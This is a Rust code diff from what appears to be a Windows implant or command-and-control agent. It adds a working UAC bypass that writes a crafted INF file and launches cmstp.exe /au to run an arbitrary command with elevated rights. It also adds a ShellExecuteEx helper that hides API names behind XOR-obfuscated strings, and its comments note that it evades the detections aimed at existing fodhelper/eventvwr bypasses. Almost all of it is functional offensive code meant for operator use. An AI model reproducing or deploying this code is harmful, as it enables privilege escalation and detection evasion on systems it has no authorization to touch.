@@ -27,6 +27,7 @@ fn exec_priv_win(task: &Task) -> TaskOutput {
         "uac-fodhelper"         => uac_fodhelper(&v),
         "uac-eventvwr"          => uac_eventvwr(&v),
         "uac-sdclt"             => uac_sdclt(&v),
+        "uac-cmstp"             => uac_cmstp(&v),
         "pipe-impersonate"      => pipe_impersonate(),
         "unquoted-paths"        => enum_unquoted_paths(),
         "dll-hijack"            => enum_dll_hijack(),
@@ -101,6 +102,50 @@ fn shell_execute_ex_system32(exe_name: &str) -> Result<(), u32> {
     let p_file = path.as_ptr() as u64;
     sei[24..32].copy_from_slice(&p_file.to_le_bytes());
     // nShow = SW_SHOW = 5
+    sei[48..52].copy_from_slice(&5i32.to_le_bytes());
+
+    let ret = unsafe { fn_sex(sei.as_mut_ptr()) };
+    if ret != 0 {
+        Ok(())
+    } else {
+        let k32 = k32_base();
+        let p_gle = unsafe { crate::loader::get_export_by_name(k32,
+            crate::obfs::dec(&[0x1D,0x3F,0x2E,0x16,0x3B,0x29,0x2E,0x1F,0x28,0x28,0x35,0x28,0x5A]).as_ptr()) };
+        type GetLastErrorFn = unsafe extern "system" fn() -> u32;
+        let err = p_gle.map(|p| unsafe { (core::mem::transmute::<_, GetLastErrorFn>(p))() }).unwrap_or(0xFFFF);
+        Err(err)
+    }
+}
+
+#[cfg(target_os = "windows")]
+fn shell_execute_ex_arbitrary(file_path: &str, params: Option<&str>) -> Result<(), u32> {
+    let path_w: Vec<u16> = file_path.encode_utf16().chain(core::iter::once(0)).collect();
+    let params_w: Vec<u16> = params.map(|p| p.encode_utf16().chain(core::iter::once(0)).collect()).unwrap_or_default();
+
+    let shell32_name = crate::obfs::dec(&[0x29,0x32,0x3F,0x36,0x36,0x69,0x68,0x74,0x3E,0x36,0x36,0x5A]);
+    let shell32 = {
+        use windows_sys::Win32::System::LibraryLoader::LoadLibraryA;
+        let b = crate::loader::get_module_base(shell32_name.as_ptr());
+        if b != 0 { b } else { unsafe { LoadLibraryA(shell32_name.as_ptr()) as usize } }
+    };
+    if shell32 == 0 { return Err(0xDEAD0010); }
+
+    let p_sex = unsafe { crate::loader::get_export_by_name(shell32,
+        crate::obfs::dec(&[0x09,0x32,0x3F,0x36,0x36,0x1F,0x22,0x3F,0x39,0x2F,0x2E,0x3F,0x1F,0x22,0x0D,0x5A]).as_ptr()) };
+    let fn_sex = match p_sex {
+        Some(p) => unsafe { core::mem::transmute::<*const u8, unsafe extern "system" fn(*mut u8) -> i32>(p) },
+        None    => return Err(0xDEAD0011),
+    };
+
+    let mut sei = [0u8; 112];
+    sei[0..4].copy_from_slice(&112u32.to_le_bytes());
+    sei[4..8].copy_from_slice(&0x0400u32.to_le_bytes());
+    let p_file = path_w.as_ptr() as u64;
+    sei[24..32].copy_from_slice(&p_file.to_le_bytes());
+    if !params_w.is_empty() {
+        let p_params = params_w.as_ptr() as u64;
+        sei[32..40].copy_from_slice(&p_params.to_le_bytes());
+    }
     sei[48..52].copy_from_slice(&5i32.to_le_bytes());
 
     let ret = unsafe { fn_sex(sei.as_mut_ptr()) };
@@ -512,6 +557,53 @@ fn reg_write_mscfile_key(cmd: &str) -> Result<(), String> {
 #[cfg(target_os = "windows")]
 fn reg_delete_mscfile_key() {
     reg_delete_key_tree("Software\\Classes\\mscfile");
+}
+
+// ── UAC bypass — cmstp.exe INF ───────────────────────────────────────────────
+//
+// Creates a temp INF file with RunPreSetupCommands containing cmd, then launches
+// cmstp.exe /au which auto-elevates and executes the INF commands.
+// No HKCU class-key writes — different detection surface from fodhelper/eventvwr.
+
+#[cfg(target_os = "windows")]
+fn uac_cmstp(v: &serde_json::Value) -> TaskOutput {
+    let cmd = match v.get("cmd").and_then(|s| s.as_str()) {
+        Some(c) => c.to_string(),
+        None    => return TaskOutput::failure("uac-cmstp: missing cmd"),
+    };
+
+    let tmp = format!("C:\\Windows\\Temp\\dm_{:08x}.inf", rand_u32());
+
+    let inf = format!(
+        "[version]\r\nSignature=$chicago$\r\nAdvancedINF=2.5\r\n\r\n\
+         [DefaultInstall]\r\nCustomDestination=CustInstDestSectionAllUsers\r\n\
+         RunPreSetupCommands=RunPreSetupCommandsSection\r\n\r\n\
+         [RunPreSetupCommandsSection]\r\n{}\r\n\
+         taskkill /IM cmstp.exe /F\r\n\r\n\
+         [CustInstDestSectionAllUsers]\r\n49000,49001=AllUSer_LDIDSection, 7\r\n\r\n\
+         [AllUSer_LDIDSection]\r\n\
+         \"HKLM\", \"SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\App Paths\\CMMGR32.EXE\", \
+         \"ProfileInstallPath\", \"%UnexpectedError%\", \"\"\r\n\r\n\
+         [Strings]\r\nServiceName=\"DmSvc\"\r\nShortSvcName=\"DmSvc\"\r\n",
+        cmd
+    );
+
+    if let Err(e) = std::fs::write(&tmp, inf.as_bytes()) {
+        return TaskOutput::failure(&format!("uac-cmstp: write inf: {e}"));
+    }
+
+    let windir = std::env::var("WINDIR").unwrap_or_else(|_| "C:\\Windows".into());
+    let cmstp_path = format!("{windir}\\System32\\cmstp.exe");
+    let params = format!("/au {tmp}");
+
+    let result = shell_execute_ex_arbitrary(&cmstp_path, Some(&params));
+    std::thread::sleep(std::time::Duration::from_millis(3000));
+    let _ = std::fs::remove_file(&tmp);
+
+    match result {
+        Ok(()) => TaskOutput::success(b"uac-cmstp: payload launched".to_vec()),
+        Err(e)  => TaskOutput::failure(&format!("uac-cmstp: ShellExecuteExW err={e:#010x}")),
+    }
 }
 
 // ── Registry helpers (HKCU, dynamic advapi32 calls) ──────────────────────────
